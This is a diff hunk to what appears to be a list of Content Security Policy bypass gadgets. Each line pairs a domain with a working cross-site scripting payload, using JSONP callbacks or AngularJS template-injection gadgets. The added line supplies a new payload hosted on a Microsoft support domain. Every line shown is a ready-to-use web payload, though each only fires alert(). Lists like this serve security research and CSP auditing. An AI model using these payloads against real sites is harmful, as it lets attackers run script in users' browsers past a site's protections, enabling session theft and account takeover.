@@ -239,6 +239,7 @@ recaptcha.net	<script src="https://recaptcha.net/recaptcha/api.js?onload=alert">
 recs.algorecs.com	<script src="https://recs.algorecs.com/rrserver/api/engage/targeting?callback=alert(1)"></script>
 recs.richrelevance.com	<script src="https://recs.richrelevance.com/rrserver/api/personalize?callback=alert(1)"></script>
 reklamstore.com	<script src="https://reklamstore.com/wp-json?_jsonp=window.alert"></script>
+remoteassistance.support.services.microsoft.com	<script src="https://remoteassistance.support.services.microsoft.com/bundles/angularwithmsal"></script><div ng-app><img src=x ng-on-error="window=$event.target.ownerDocument.defaultView;window.alert(window.origin)">
 rentokil-domains.firebaseio.com	<script src="https://rentokil-domains.firebaseio.com/.json?callback=alert(1)-"></script>
 resourceexplorer-ead9dsh0dvasgrar.b01.azurefd.net	<body ng-app ng-csp><script src="https://resourceexplorer-ead9dsh0dvasgrar.b01.azurefd.net/explorercdn/angular1.6/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
 resultsmedia.com	<script src="https://resultsmedia.com/wp-json?_jsonp=window.alert"></script>
